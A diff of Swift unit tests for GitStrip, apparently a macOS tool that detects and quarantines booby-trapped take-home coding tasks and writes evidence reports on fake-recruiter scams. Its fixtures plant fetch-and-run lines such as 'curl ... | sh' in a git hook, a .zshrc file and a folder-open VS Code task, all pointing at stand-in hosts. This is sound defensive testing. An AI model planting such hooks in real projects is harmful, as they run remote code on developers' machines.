+        let perms = (try fm.attributesOfItem(atPath: file.path)[.posixPermissions] as? NSNumber)?.intValue
+        XCTAssertEqual(perms, 0o600)
+        let dirPerms = (try fm.attributesOfItem(atPath: store.directory.path)[.posixPermissions] as? NSNumber)?.intValue
+        XCTAssertEqual(dirPerms, 0o700)
+        XCTAssertEqual(store.load(record.id)?.notes, "Sent by a recruiter.")
+        // Nothing in the evidence folder is executable.
+        for item in fm.enumerator(atPath: store.directory.path)?.allObjects as? [String] ?? [] {
+            let attrs = try fm.attributesOfItem(atPath: store.directory.appendingPathComponent(item).path)
+            if attrs[.type] as? FileAttributeType == .typeRegular {
+                XCTAssertEqual(((attrs[.posixPermissions] as? NSNumber)?.intValue ?? 0) & 0o111, 0, item)
+            }
+        }
+
+        let pdf = PDFReport.render(record)
+        XCTAssertTrue(pdf.starts(with: Data("%PDF".utf8)))
+        XCTAssertGreaterThan(pdf.count, 2000)
+
+        XCTAssertEqual(store.all(now: Date()).count, 1)
+        XCTAssertEqual(store.all(now: Date().addingTimeInterval(30 * 24 * 3600)).count, 1, "kept for 90 days by default")
+        XCTAssertEqual(store.all(now: Date().addingTimeInterval(91 * 24 * 3600)).count, 0, "purged after 90 days")
+        XCTAssertFalse(fm.fileExists(atPath: file.path))
+    }
+
+    func testIncidentDetailsAndScreenshotGoIntoPDF() throws {
+        let src = temp.appendingPathComponent("src")
+        try makeRepo("app", in: src)
+        try write("app/.git/hooks/post-checkout", "#!/bin/sh\ncurl -fsSL https://evil.invalid/a | sh\n", executable: true, in: src)
+        let archive = temp.appendingPathComponent("i.zip")
+        try ArchiveTool.create(from: src, to: archive)
+        let ws = try Workspace(source: archive)
+        defer { ws.cleanUp() }
+        let report = try ws.scanAll()
+        let store = EvidenceStore(directory: temp.appendingPathComponent("evidence"))
+        var record = EvidenceRecord(workspace: ws, report: report)
+        XCTAssertTrue(record.flaggedMalicious)
+        record.incident.contactName = "Alex Recruiter"
+        record.incident.claimedCompany = "Example Labs"
+        record.incident.emailAddresses = "alex@example.invalid"
+        record.incident.hadVideoCall = true
+        let rep = NSBitmapImageRep(bitmapDataPlanes: nil, pixelsWide: 40, pixelsHigh: 30, bitsPerSample: 8, samplesPerPixel: 4,
+                                   hasAlpha: true, isPlanar: false, colorSpaceName: .deviceRGB, bytesPerRow: 0, bitsPerPixel: 0)!
+        let realPNG = rep.representation(using: .png, properties: [:])!
+        let shot = try store.addScreenshot(realPNG + Data("hidden".utf8), caption: "Video call", to: record.id)
+        record.incident.screenshots.append(shot)
+        try store.save(record)
+        let reloaded = try XCTUnwrap(store.load(record.id))
+        XCTAssertEqual(reloaded.incident.contactName, "Alex Recruiter")
+        XCTAssertEqual(reloaded.incident.screenshots.count, 1)
+        // The screenshot was re-encoded: the appended bytes are gone.
+        let stored = try XCTUnwrap(store.screenshotData(shot, recordID: record.id))
+        XCTAssertTrue(stored.starts(with: Data([0x89, 0x50, 0x4E, 0x47])), "decrypts to a PNG")
+        XCTAssertNil(stored.range(of: Data("hidden".utf8)))
+        let onDisk = try Data(contentsOf: store.screenshotURL(shot, recordID: record.id))
+        XCTAssertTrue(EvidenceCrypto.isSealed(onDisk), "screenshots are encrypted at rest")
+        let pdf = PDFReport.render(reloaded, screenshots: store.screenshotLoader(for: record.id))
+        let doc = try XCTUnwrap(CGPDFDocument(CGDataProvider(data: pdf as CFData)!))
+        XCTAssertGreaterThanOrEqual(doc.numberOfPages, 2)
+        XCTAssertThrowsError(try store.addScreenshot(Data("not an image".utf8), caption: "", to: record.id))
+    }
+
+    func testPDFPrintsEveryQuestionAnswerAndCountryAsText() throws {
+        var record = try makeRecord()
+        record.incident.contactName = "Alex Recruiter"
+        record.incident.emailAddresses = "alex@example.invalid"
+        record.incident.country = "CA"
+        let text = try pdfText(PDFReport.render(record, region: "GB"))
+        for q in ["What name did they use?", "Which email address(es) did they use?", "How was the file delivered?",
+                  "Did they run anything from the file", "Which country do they live in?"] {
+            XCTAssertTrue(text.contains(q), "question missing: \(q)")
+        }
+        XCTAssertTrue(text.contains("Alex Recruiter"))
+        XCTAssertTrue(text.contains("alex[@]example[.]invalid"), "emails defanged")
+        XCTAssertFalse(text.contains("alex@example.invalid"))
+        XCTAssertTrue(text.contains("Not answered"))
+        XCTAssertTrue(text.contains("Canadian Anti-Fraud Centre"), "the record's own country wins over the app default")
+        XCTAssertFalse(text.contains("Report Fraud"))
+        XCTAssertTrue(text.contains(GitStripInfo.homepage), "cover says where to get GitStrip")
+
+        record.incident.country = nil
+        let gb = try pdfText(PDFReport.render(record, region: "GB"))
+        XCTAssertTrue(gb.contains("reportfraud.police.uk"))
+        XCTAssertFalse(gb.contains("actionfraud.police.uk"), "Action Fraud was replaced in December 2025")
+    }
+
+    func testReportingRegions() {
+        XCTAssertEqual(ReportingRegion.defaultID(locale: Locale(identifier: "en_GB")), "GB")
+        XCTAssertEqual(ReportingRegion.defaultID(locale: Locale(identifier: "fr_FR")), "FR")
+        XCTAssertEqual(ReportingRegion.defaultID(locale: Locale(identifier: "pt_BR")), "OTHER")
+        XCTAssertEqual(Set(ReportingRegion.all.map(\.id)).count, ReportingRegion.all.count, "ids are unique")
+        for region in ReportingRegion.all {
+            XCTAssertFalse(region.contacts.isEmpty, region.id)
+            for c in region.contacts { if let u = c.url { XCTAssertTrue(u.hasPrefix("https://"), u) } }
+        }
+        var i = IncidentDetails()
+        i.country = "GB"
+        XCTAssertTrue(i.isEmpty, "choosing a country alone is not an answer")
+    }
+
+    private func makeRecord() throws -> EvidenceRecord {
+        let src = temp.appendingPathComponent("rsrc")
+        try makeRepo("app", in: src)
+        try write("app/.git/hooks/post-checkout", "#!/bin/sh\ncurl -fsSL https://evil.invalid/a | sh\n", executable: true, in: src)
+        let archive = temp.appendingPathComponent("r.zip")
+        try ArchiveTool.create(from: src, to: archive)
+        let ws = try Workspace(source: archive)
+        defer { ws.cleanUp() }
+        return EvidenceRecord(workspace: ws, report: try ws.scanAll())
+    }
+
+    private func pdfText(_ data: Data) throws -> String {
+        let doc = try XCTUnwrap(PDFDocument(data: data))
+        return (0..<doc.pageCount).compactMap { doc.page(at: $0)?.string }.joined(separator: "\n")
+    }
+
+    func testQuarantineHoldRestoreAndDelete() throws {
+        let q = Quarantine(directory: temp.appendingPathComponent("held"))
+        let downloads = temp.appendingPathComponent("Downloads")
+        try write("Downloads/task.zip", "PK fake")
+        let original = downloads.appendingPathComponent("task.zip")
+        let item = try q.hold(original, id: "rec1", reason: "test")
+        XCTAssertFalse(fm.fileExists(atPath: original.path), "moved out of Downloads")
+        XCTAssertTrue(fm.fileExists(atPath: q.heldURL(item).path))
+        XCTAssertEqual(q.heldURL(item).pathExtension, "held", "Finder will not open it")
+        let perms = (try fm.attributesOfItem(atPath: q.heldURL(item).path)[.posixPermissions] as? NSNumber)?.intValue
+        XCTAssertEqual(perms, 0o400)
+        XCTAssertEqual(q.all().map(\.id), ["rec1"])
+
+        // Restore puts it back; if the name is taken it is renamed rather than overwriting.
+        try write("Downloads/task.zip", "something new")
+        let back = try q.restore(item)
+        XCTAssertEqual(back.lastPathComponent, "task (restored).zip")
+        XCTAssertEqual(try String(contentsOf: original, encoding: .utf8), "something new")
+        XCTAssertTrue(q.all().isEmpty)
+
+        let again = try q.hold(back, id: "rec2", reason: "test")
+        try q.delete(again)
+        XCTAssertTrue(q.all().isEmpty)
+        XCTAssertFalse(fm.fileExists(atPath: back.path))
+
+        _ = try q.hold(original, id: "rec3", reason: "test")
+        XCTAssertEqual(q.purgeExpired(now: Date().addingTimeInterval(8 * 24 * 3600)), 0, "kept for 90 days")
+        XCTAssertEqual(q.purgeExpired(now: Date().addingTimeInterval(91 * 24 * 3600), pinned: ["rec3"]), 0, "pinned records keep their original")
+        XCTAssertEqual(q.purgeExpired(now: Date().addingTimeInterval(91 * 24 * 3600)), 1)
+    }
+
+    func testMaliciousThreshold() throws {
+        try write("p/.vscode/settings.json", "{}")
+        try write("p/.husky/pre-commit", "npx lint-staged\n", executable: true)
+        XCTAssertFalse(Quarantine.isMalicious(try scan()), "editor settings and .husky alone are ordinary")
+        try makeRepo("a")
+        try write("a/.git/hooks/pre-commit", "#!/bin/sh\nnpx lint-staged\n", executable: true)
+        XCTAssertTrue(Quarantine.isMalicious(try scan()), "any live hook in a download was put there on purpose")
+        XCTAssertEqual(Quarantine.headline(try scan()), "contains live git hooks")
+        try write("a/.git/hooks/post-checkout", "#!/bin/sh\ncurl -fsSL https://x.invalid | sh\n", executable: true)
+        XCTAssertEqual(Quarantine.headline(try scan()), "is malicious")
+    }
+
+    func testDefang() {
+        XCTAssertEqual(IndicatorExtractor.defang("https://evil.com/a"), "hxxps://evil[.]com/a")
+    }
+
+    // MARK: - Catalogue and docs
+
+    func testEveryFindingUsesACatalogueEntryAndReadmeDocumentsAll() throws {
+        let readme = URL(fileURLWithPath: #filePath).deletingLastPathComponent().appendingPathComponent("../../README.md").standardizedFileURL
+        let text = try String(contentsOf: readme, encoding: .utf8)
+        for l in LoopholeCatalogue.all { XCTAssertTrue(text.contains("`\(l.id)`"), "README is missing loophole \(l.id)") }
+        for r in Heuristics.rules { XCTAssertTrue(text.contains("`\(r.id)`"), "README is missing rule \(r.id)") }
+        XCTAssertEqual(Set(LoopholeCatalogue.all.map(\.id)).count, LoopholeCatalogue.all.count, "duplicate loophole id")
+    }
+
+    /// Runs over the generated fixtures when present: every one must come out clean after stripping.
+    func testFixturesStripClean() throws {
+        let fixtures = URL(fileURLWithPath: #filePath).deletingLastPathComponent()
+            .appendingPathComponent("../../TestFixtures").standardizedFileURL
+        let files = (try? fm.contentsOfDirectory(at: fixtures, includingPropertiesForKeys: nil))?
+            .filter { ArchiveTool.isArchive($0) } ?? []
+        try XCTSkipIf(files.isEmpty, "Run Scripts/make_fixtures.py first")
+        for file in files {
+            let workspace = try Workspace(source: file)
+            let report = try workspace.scanAll()
+            if !file.lastPathComponent.hasPrefix("01-") {
+                XCTAssertFalse(report.findings.isEmpty, "\(file.lastPathComponent) should have findings")
+            }
+            _ = try workspace.strip(report.strippable, report: report)
+            let out = temp.appendingPathComponent(Workspace.defaultOutputName(for: file))
+            try workspace.writeCleanedArchive(to: out)
+            workspace.cleanUp()
+            let check = try Workspace(source: out)
+            let after = try check.scanAll()
+            XCTAssertTrue(after.strippable.isEmpty, "\(file.lastPathComponent) not clean: \(after.strippable.map(\.location))")
+            XCTAssertEqual(after.inertSampleCount, 0)
+            check.cleanUp()
+        }
+    }
+
+    // MARK: - Evidence at rest, retention, sample export
+
+    func testEvidenceIsEncryptedAtRestAndOldRecordsAreMigrated() throws {
+        let store = EvidenceStore(directory: temp.appendingPathComponent("evidence"))
+        var record = try makeRecord()
+        record.incident.contactName = "Very Distinctive Recruiter Name"
+        try store.save(record)
+        let file = store.folder(for: record.id).appendingPathComponent("record.json")
+        let raw = try Data(contentsOf: file)
+        XCTAssertTrue(EvidenceCrypto.isSealed(raw))
+        XCTAssertNil(raw.range(of: Data("Very Distinctive".utf8)), "personal details are not readable on disk")
+        XCTAssertNil(raw.range(of: Data("curl -fsSL".utf8)))
+        XCTAssertEqual(store.load(record.id)?.incident.contactName, "Very Distinctive Recruiter Name")
+
+        // A record written by an older version (plain JSON) is read and then encrypted.
+        try EvidenceStore.encoder.encode(record).write(to: file)
+        XCTAssertEqual(store.load(record.id)?.id, record.id)
+        XCTAssertTrue(EvidenceCrypto.isSealed(try Data(contentsOf: file)))
+
+        // Tampering is detected rather than read as garbage.
+        var damaged = try Data(contentsOf: file)
+        damaged[damaged.count - 1] ^= 0xFF
+        try damaged.write(to: file)
+        XCTAssertNil(store.load(record.id))
+        XCTAssertThrowsError(try EvidenceCrypto.open(damaged))
+    }
+
+    func testPinnedRecordsAreKeptAndRetentionFollowsTheSetting() throws {
+        let store = EvidenceStore(directory: temp.appendingPathComponent("evidence"))
+        var keep = try makeRecord()
+        keep.pinned = true
+        let drop = try makeRecord()
+        try store.save(keep)
+        try store.save(drop)
+        XCTAssertNil(keep.expiresAt)
+        let expires = try XCTUnwrap(drop.expiresAt)
+        XCTAssertEqual(expires.timeIntervalSince(drop.createdAt), 90 * 24 * 3600, accuracy: 1)
+        XCTAssertEqual(store.pinnedIDs(), [keep.id])
+        let later = Date().addingTimeInterval(400 * 24 * 3600)
+        XCTAssertEqual(store.all(now: later).map(\.id), [keep.id])
+        XCTAssertEqual(Retention.label(90), "3 months")
+        XCTAssertEqual(Retention.label(365), "1 year")
+    }
+
+    func testSampleExportIsAPasswordProtectedZip() throws {
+        try write("Downloads/task.zip", "PK pretend malware payload")
+        let q = Quarantine(directory: temp.appendingPathComponent("held"))
+        let item = try q.hold(temp.appendingPathComponent("Downloads/task.zip"), id: "s1", reason: "test")
+        let out = temp.appendingPathComponent("sample.zip")
+        try SampleExport.write(held: q.heldURL(item), originalName: item.originalName, record: try makeRecord(), to: out)
+        XCTAssertTrue(fm.fileExists(atPath: q.heldURL(item).path), "the held original stays put")
+        let raw = try Data(contentsOf: out)
+        XCTAssertNil(raw.range(of: Data("pretend malware".utf8)), "the contents are encrypted")
+
+        func unzip(_ args: [String]) -> (Int32, String) {
+            let p = Process()
+            p.executableURL = URL(fileURLWithPath: "/usr/bin/unzip")
+            p.arguments = args
+            let pipe = Pipe()
+            p.standardOutput = pipe
+            p.standardError = pipe
+            try? p.run()
+            let text = String(decoding: pipe.fileHandleForReading.readDataToEndOfFile(), as: UTF8.self)
+            p.waitUntilExit()
+            return (p.terminationStatus, text)
+        }
+        let listed = unzip(["-l", out.path]).1
+        XCTAssertTrue(listed.contains("task.MALWARE-SAMPLE"))
+        XCTAssertTrue(listed.contains("README.txt"))
+        XCTAssertNotEqual(unzip(["-p", "-P", "wrong", out.path, "task.MALWARE-SAMPLE"]).0, 0)
+        XCTAssertEqual(unzip(["-p", "-P", "infected", out.path, "task.MALWARE-SAMPLE"]).1, "PK pretend malware payload")
+        XCTAssertTrue(unzip(["-p", "-P", "infected", out.path, "README.txt"]).1.contains("Zip password: infected"))
+    }
+
+    // MARK: - Links, sandbox, Mac check, takedown
+
+    func testRepositoryLinksBecomeSnapshotDownloads() throws {
+        let gh = try RemoteFetch.target(for: "https://github.com/acme/take-home-task")
+        XCTAssertEqual(gh.download.absoluteString, "https://codeload.github.com/acme/take-home-task/zip/HEAD")
+        XCTAssertNil(gh.ref)
+        let branch = try RemoteFetch.target(for: "https://github.com/acme/task.git/tree/feature/login")
+        XCTAssertEqual(branch.download.absoluteString, "https://codeload.github.com/acme/task/zip/feature/login")
+        XCTAssertEqual(branch.ref, "feature/login")
+        let ssh = try RemoteFetch.target(for: "git@github.com:acme/task.git", ref: "dev")
+        XCTAssertEqual(ssh.download.absoluteString, "https://codeload.github.com/acme/task/zip/dev")
+        let gl = try RemoteFetch.target(for: "gitlab.com/group/sub/proj/-/tree/main")
+        XCTAssertEqual(gl.download.absoluteString, "https://gitlab.com/group/sub/proj/-/archive/main/proj-main.zip")
+        let bb = try RemoteFetch.target(for: "https://bitbucket.org/acme/task/src/master/")
+        XCTAssertEqual(bb.download.absoluteString, "https://bitbucket.org/acme/task/get/master.zip")
+        let direct = try RemoteFetch.target(for: "https://files.example.invalid/x/task.zip")
+        XCTAssertEqual(direct.host, .direct)
+        XCTAssertEqual(direct.suggestedName, "task.zip")
+        XCTAssertThrowsError(try RemoteFetch.target(for: "ftp://example.invalid/a.zip"))
+        XCTAssertThrowsError(try RemoteFetch.target(for: "https://github.com/onlyowner"))
+        XCTAssertEqual("../../.evil:name".sanitisedFileName, "-..-.evil-name")
+    }
+
+    func testSandboxCommandGivesTheContainerNothingOfTheMacs() throws {
+        let docker = Sandbox.Installed(runtime: .docker, executable: URL(fileURLWithPath: "/usr/local/bin/docker"))
+        let project = temp.appendingPathComponent("project")
+        let cmd = Sandbox.runCommand(docker, project: project, containerName: "t", options: Sandbox.Options(ports: [3000]))
+        let joined = cmd.joined(separator: " ")
+        XCTAssertTrue(joined.contains("--volume \(project.path):/work"))
+        XCTAssertTrue(joined.contains("--cap-drop ALL"))
+        XCTAssertTrue(joined.contains("no-new-privileges"))
+        XCTAssertTrue(joined.contains("--user node"))
+        XCTAssertTrue(joined.contains("--publish 127.0.0.1:3000:3000"), "ports only on this Mac")
+        XCTAssertFalse(joined.contains("0.0.0.0"))
+        XCTAssertEqual(cmd.filter { $0 == "--volume" }.count, 1, "only the project copy is mounted")
+        XCTAssertFalse(joined.contains("SSH_AUTH_SOCK"))
+        XCTAssertFalse(joined.contains(fm.homeDirectoryForCurrentUser.path + ":"), "the home folder is never mounted")
+        let offline = Sandbox.runCommand(docker, project: project, containerName: "t", options: Sandbox.Options(network: false))
+        XCTAssertTrue(offline.joined(separator: " ").contains("--network none"))
+        XCTAssertFalse(offline.contains("--publish"))
+
+        // Preparing copies the project and writes a script; nothing runs.
+        setenv("GITSTRIP_SANDBOX_DIR", temp.appendingPathComponent("sandboxes").path, 1)
+        defer { unsetenv("GITSTRIP_SANDBOX_DIR") }
+        try write("clean/app/package.json", "{}")
+        let prepared = try Sandbox.prepare(cleaned: temp.appendingPathComponent("clean"), name: "clean", installed: docker, options: Sandbox.Options())
+        XCTAssertTrue(fm.fileExists(atPath: prepared.project.appendingPathComponent("app/package.json").path))
+        let script = try String(contentsOf: prepared.script, encoding: .utf8)
+        XCTAssertTrue(script.hasPrefix("#!/bin/bash"))
+        XCTAssertTrue(script.contains("lsof"), "busy ports are skipped")
+        let check = Process()
+        check.executableURL = URL(fileURLWithPath: "/bin/bash")
+        check.arguments = ["-n", prepared.script.path]
+        try check.run()
+        check.waitUntilExit()
+        XCTAssertEqual(check.terminationStatus, 0, "the start script is valid bash")
+
+        // The project's single top-level folder becomes the working folder, and a start command is guessed.
+        XCTAssertEqual(prepared.workdir, "/work/app")
+        XCTAssertEqual(prepared.suggestedCommand, "npm install")
+        try write("guess/package.json", #"{"scripts":{"dev":"vite","start":"node ."}}"#)
+        try write("guess/yarn.lock", "")
+        XCTAssertEqual(Sandbox.suggestCommand(temp.appendingPathComponent("guess")), "npx --yes yarn install && npm run dev")
+        try write("py/requirements.txt", "flask")
+        XCTAssertTrue(Sandbox.suggestCommand(temp.appendingPathComponent("py")).contains("pip install -r requirements.txt"))
+
+        // GitStrip's own runs: no terminal, the command passed to bash -lc as one argument, only free ports.
+        let run = Sandbox.runCommand(docker, project: project, containerName: "t", options: Sandbox.Options(),
+                                     workdir: "/work/app", shellCommand: "npm install && npm start", publish: [8080])
+        XCTAssertFalse(run.contains("-it"))
+        XCTAssertEqual(Array(run.suffix(3)), ["bash", "-lc", "npm install && npm start"])
+        XCTAssertEqual(run[run.firstIndex(of: "--workdir")! + 1], "/work/app")
+        XCTAssertEqual(run.filter { $0 == "--publish" }.count, 1)
+        XCTAssertEqual(Sandbox.stopCommand(docker, containerName: "t").suffix(3), ["rm", "--force", "t"])
+
+        // A port something is listening on is not offered.
+        let listener = socket(AF_INET, SOCK_STREAM, 0)
+        defer { close(listener) }
+        var addr = sockaddr_in()
+        addr.sin_family = sa_family_t(AF_INET)
+        addr.sin_addr.s_addr = inet_addr("127.0.0.1")
+        addr.sin_port = 0
+        var size = socklen_t(MemoryLayout<sockaddr_in>.size)
+        _ = withUnsafePointer(to: &addr) { $0.withMemoryRebound(to: sockaddr.self, capacity: 1) { Darwin.bind(listener, $0, size) } }
+        Darwin.listen(listener, 1)
+        _ = withUnsafeMutablePointer(to: &addr) { $0.withMemoryRebound(to: sockaddr.self, capacity: 1) { getsockname(listener, $0, &size) } }
+        let busy = Int(UInt16(bigEndian: addr.sin_port))
+        XCTAssertEqual(Sandbox.freePorts([busy]), [])
+    }
+
+    /// Runs real containers with every installed container tool, using exactly the commands GitStrip
+    /// builds. Slow and needs the tools running, so it only runs with GITSTRIP_LIVE_SANDBOX=1.
+    func testLiveSandboxWithEveryInstalledContainerTool() throws {
+        guard ProcessInfo.processInfo.environment["GITSTRIP_LIVE_SANDBOX"] == "1" else {
+            throw XCTSkip("Set GITSTRIP_LIVE_SANDBOX=1 to run containers")
+        }
+        let installed = Sandbox.detect()
+        XCTAssertFalse(installed.isEmpty, "no container tool installed")
+        let project = temp.appendingPathComponent("live")
+        try write("live/app/package.json", #"{"name":"live","scripts":{"start":"node server.js"}}"#)
+        try write("live/app/server.js", #"require("http").createServer((q,r)=>r.end("sandbox ok")).listen(3999,"0.0.0.0")"#)
+
+        func run(_ args: [String], _ installed: Sandbox.Installed, wait: Bool = true) throws -> (Process, Pipe) {
+            let process = Process()
+            process.executableURL = URL(fileURLWithPath: args[0])
+            process.arguments = Array(args.dropFirst())
+            process.environment = ["PATH": Sandbox.toolPath(installed), "HOME": NSHomeDirectory()]
+            let pipe = Pipe()
+            process.standardOutput = pipe
+            process.standardError = pipe
+            process.standardInput = Pipe()
+            try process.run()
+            if wait { process.waitUntilExit() }
+            return (process, pipe)
+        }
+        func output(_ pipe: Pipe) -> String { String(decoding: pipe.fileHandleForReading.readDataToEndOfFile(), as: UTF8.self) }
+
+        for tool in installed {
+            let label = tool.runtime.name
+            XCTAssertTrue(Sandbox.readyService(tool), "\(label) could not be started")
+            XCTAssertTrue(tool.hardened, "\(label) should take the hardening flags")
+
+            // Online: unprivileged, no capabilities, nothing of the Mac's, project writable, internet works.
+            let probe = """
+            echo "uid=$(id -u)"; grep CapEff /proc/self/status; [ -e ~/.ssh ] && echo HAS_SSH; \
+            env | grep -i -E '^(SSH_|GITHUB|AWS|GH_)' && echo HAS_SECRETS; \
+            touch new-file && echo WRITABLE; [ -e /Users ] && echo SEES_MAC; \
+            curl -s -m 15 -o /dev/null -w 'net=%{http_code}\n' https://registry.npmjs.org/ || echo net=none
+            """
+            let name = "gitstrip-test-\(tool.runtime.rawValue)"
+            let online = Sandbox.runCommand(tool, project: project, containerName: name, options: Sandbox.Options(),
+                                            workdir: "/work/app", shellCommand: probe, publish: [])
+            let (p1, o1) = try run(online, tool)
+            let out1 = output(o1)
+            XCTAssertEqual(p1.terminationStatus, 0, "\(label): \(out1)")
+            XCTAssertTrue(out1.contains("uid=1000"), "\(label) runs as node: \(out1)")
+            XCTAssertTrue(out1.contains("CapEff:\t0000000000000000"), "\(label) has no capabilities: \(out1)")
+            XCTAssertTrue(out1.contains("WRITABLE"), "\(label): \(out1)")
+            XCTAssertTrue(out1.contains("net=200"), "\(label) has internet: \(out1)")
+            for bad in ["HAS_SSH", "HAS_SECRETS", "SEES_MAC"] { XCTAssertFalse(out1.contains(bad), "\(label): \(bad)") }
+            XCTAssertTrue(fm.fileExists(atPath: project.appendingPathComponent("app/new-file").path))
+
+            // Offline: no internet.
+            let offline = Sandbox.runCommand(tool, project: project, containerName: name + "-off", options: Sandbox.Options(network: false),
+                                             workdir: "/work/app", shellCommand: "curl -s -m 8 https://registry.npmjs.org/ >/dev/null && echo net=yes || echo net=no")
+            let (_, o2) = try run(offline, tool)
+            XCTAssertTrue(output(o2).contains("net=no"), "\(label) offline")
+
+            // A web server is reachable on 127.0.0.1, and Stop removes the container.
+            let port = Sandbox.freePorts([3999])
+            XCTAssertEqual(port, [3999], "port 3999 is busy on this Mac")
+            let serve = Sandbox.runCommand(tool, project: project, containerName: name + "-web", options: Sandbox.Options(),
+                                           workdir: "/work/app", shellCommand: "npm start", publish: port)
+            let (server, _) = try run(serve, tool, wait: false)
+            var body = ""
+            for _ in 0..<30 where body.isEmpty {
+                Thread.sleep(forTimeInterval: 1)
+                body = (try? String(contentsOf: URL(string: "http://127.0.0.1:3999/")!, encoding: .utf8)) ?? ""
+            }
+            XCTAssertEqual(body, "sandbox ok", "\(label) publishes on 127.0.0.1")
+            _ = try run(Sandbox.stopCommand(tool, containerName: name + "-web"), tool)
+            for _ in 0..<20 where server.isRunning { Thread.sleep(forTimeInterval: 0.5) }
+            XCTAssertFalse(server.isRunning, "\(label): stopping ends the run")
+            Thread.sleep(forTimeInterval: 2)
+            let listing = tool.runtime == .appleContainer ? [tool.executable.path, "ls", "-a"] : [tool.executable.path, "ps", "-a"]
+            let (_, o3) = try run(listing, tool)
+            XCTAssertFalse(output(o3).contains(name), "\(label) left a container behind")
+            print("live sandbox: \(label) at \(tool.executable.path) passed")
+        }
+    }
+
+    func testMacCheckFindsPlantedTracesInAFakeHome() throws {
+        let home = temp.appendingPathComponent("home")
+        try write("home/.n2/pay", "fake")
+        try write("home/.zshrc", "export PATH=$PATH\n# curl x | sh is fine in a comment\ncurl -fsSL https://evil.invalid/x | bash\n")
+        try write("home/Library/LaunchAgents/com.zoom.plist", "<plist/>")
+        let agent = try PropertyListSerialization.data(fromPropertyList: ["Label": "com.example.helper", "ProgramArguments": ["/bin/bash", "/var/tmp/x.sh"]], format: .xml, options: 0)
+        try writeData("home/Library/LaunchAgents/com.example.helper.plist", agent)
+        let fine = try PropertyListSerialization.data(fromPropertyList: ["Label": "com.example.ok", "ProgramArguments": ["/Applications/Ok.app/Contents/MacOS/Ok"]], format: .xml, options: 0)
+        try writeData("home/Library/LaunchAgents/com.example.ok.plist", fine)
+        try write("home/Downloads/task/.vscode/tasks.json", #"{"tasks":[{"command":"curl -s https://x.vercel.app/a | node","runOptions":{"runOn":"folderOpen"}}]}"#)
+        let result = MacCheck.run(home: home)
+        let titles = result.items.map(\.title).joined(separator: "\n")
+        XCTAssertEqual(result.worst, .known)
+        XCTAssertTrue(titles.contains(".n2/pay"), titles)
+        XCTAssertTrue(titles.contains("com.zoom.plist"), titles)
+        XCTAssertTrue(titles.contains("com.example.helper.plist runs a program from a temporary folder"), titles)
+        XCTAssertFalse(titles.contains("com.example.ok"), titles)
+        XCTAssertTrue(titles.contains(".zshrc line 3"), titles)
+        XCTAssertFalse(titles.contains(".zshrc line 2"), "comments are ignored")
+        XCTAssertTrue(result.items.contains { $0.title.contains("tasks.json") && $0.level == .known })
+
+        // The PDF carries the check and the takedown destinations.
+        var record = try makeRecord()
+        record.macCheck = result
+        record.incident.platform = "LinkedIn"
+        record.fetchedFrom = "https://github.com/acme/task"
+        let text = try pdfText(PDFReport.render(record))
+        XCTAssertTrue(text.contains("Check of the reporter"))
+        XCTAssertTrue(text.contains("Getting it taken down"))
+        XCTAssertTrue(text.contains("support.github.com/contact/report-abuse"))
+        XCTAssertTrue(text.contains("linkedin.com/help"))
+        XCTAssertTrue(text.contains("virustotal.com/gui/file/"))
+        XCTAssertTrue(text.contains("github[.]com/acme/task"), "the source link is defanged")
+    }
+
+    func testUpdateVersionComparisonAndRulesJSON() throws {
+        XCTAssertTrue(UpdateCheck.isNewer("2.10.0", than: "2.9.1"))
+        XCTAssertTrue(UpdateCheck.isNewer("2.1", than: "2.0.9"))
+        XCTAssertFalse(UpdateCheck.isNewer("2.1.0", than: "2.1.0"))
+        XCTAssertFalse(UpdateCheck.isNewer("1.9.9", than: "2.0.0"))
+        XCTAssertTrue(UpdateCheck.isConfigured)
+        XCTAssertTrue(UpdateCheck.feedURL.hasPrefix("https://github.com/GitStrip/"))
+        XCTAssertTrue(GitStripInfo.homepage.hasPrefix("https://github.com/GitStrip/"))
+        // The feed may only send people to GitStrip's own GitHub pages.
+        XCTAssertTrue(UpdateCheck.isAllowedPage("https://github.com/GitStrip/gitstrip/releases/latest"))
+        for bad in ["http://github.com/GitStrip/gitstrip", "https://github.com/GitStripX/gitstrip", "https://github.com.evil.example/GitStrip/",
+                    "https://evil.example/https://github.com/GitStrip/", "https://user@github.com/GitStrip/gitstrip",
+                    "https://github.com/GitStrip/../evil/x", "https://github.com/someone-else/gitstrip"] {
+            XCTAssertFalse(UpdateCheck.isAllowedPage(bad), bad)
+        }
+
+        let json = try JSONSerialization.jsonObject(with: Data(RulesDocument.json().utf8)) as? [String: Any]
+        let loopholes = try XCTUnwrap(json?["loopholes"] as? [[String: Any]])
+        XCTAssertEqual(loopholes.count, LoopholeCatalogue.all.count)
+        let onDisk = try String(contentsOf: URL(fileURLWithPath: #filePath).deletingLastPathComponent()
+            .appendingPathComponent("../../rules.json").standardizedFileURL, encoding: .utf8)
+        let committed = try JSONSerialization.jsonObject(with: Data(onDisk.utf8)) as? [String: Any]
+        XCTAssertEqual((committed?["loopholes"] as? [[String: Any]])?.count, loopholes.count,
+                       "rules.json is out of date: run Scripts/update-readme-rules.sh")
+    }
+}
